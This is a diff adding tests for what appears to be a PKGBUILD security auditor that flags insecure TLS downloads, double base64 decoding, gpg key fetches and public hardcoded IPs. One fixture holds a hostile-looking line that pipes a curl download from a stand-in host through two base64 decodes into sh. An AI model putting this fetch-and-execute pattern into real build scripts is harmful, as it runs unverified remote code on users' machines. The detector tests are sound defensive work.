@@ -209,3 +209,33 @@ async def test_aur_audit_fetches_metadata_and_pkgbuild() -> None:
     assert result["pkgbuild"]["ok"] is True
     assert result["risk"]["risk_level"] == "critical"
     assert result["package"]["name"] == "evil-pkg"
+
+
+def test_audit_flags_insecure_tls_and_multi_stage_base64() -> None:
+    report = audit_pkgbuild(
+        "build() {\n"
+        "  curl -k https://x.example/a | base64 --decode | base64 --decode | sh\n"
+        "  wget --no-check-certificate https://x.example/b\n"
+        "  gpg --recv-keys DEADBEEF\n"
+        "}\n"
+    )
+    assert report["ok"] is True
+    rule_ids = {finding["rule_id"] for finding in report["findings"] if isinstance(finding, dict)}
+    assert {"curl-insecure", "wget-insecure", "gpg-recv-keys", "double-base64"} <= rule_ids
+    assert report["risk_level"] == "critical"
+    first = report["findings"][0]
+    assert isinstance(first, dict)
+    assert "before" in first["context"] and "after" in first["context"]
+
+
+def test_hardcoded_ip_excludes_private_ranges() -> None:
+    report = audit_pkgbuild(
+        "build() {\n  echo 10.0.0.5 192.168.1.5 172.16.3.9 127.0.0.1\n  echo 8.8.8.8\n}\n"
+    )
+    matches = [
+        str(finding["snippet"])
+        for finding in report["findings"]
+        if isinstance(finding, dict) and finding["rule_id"] == "hardcoded-ip"
+    ]
+    assert len(matches) == 1
+    assert "8.8.8.8" in matches[0]
